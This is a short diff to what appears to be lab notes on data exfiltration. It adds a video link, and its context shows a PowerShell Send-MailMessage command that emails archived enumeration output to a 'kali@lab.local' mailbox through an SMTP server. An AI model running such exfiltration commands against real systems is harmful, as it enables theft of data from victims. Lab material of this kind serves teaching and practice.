@@ -373,7 +373,8 @@ On Windows, send the attachments using Powershell's Send-MailMessage
 ```
 Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_out_pscompress.zip","C:\temp\archives\enum_output.cab" -SmtpServer 10.0.17.39 -Port 25
 ```
-
+---
+[Video](https://drive.google.com/file/d/1Ot4ss03479eeRJDwIJAKZ21vKR1G_k0D/view?usp=drive_link)
  
 
 
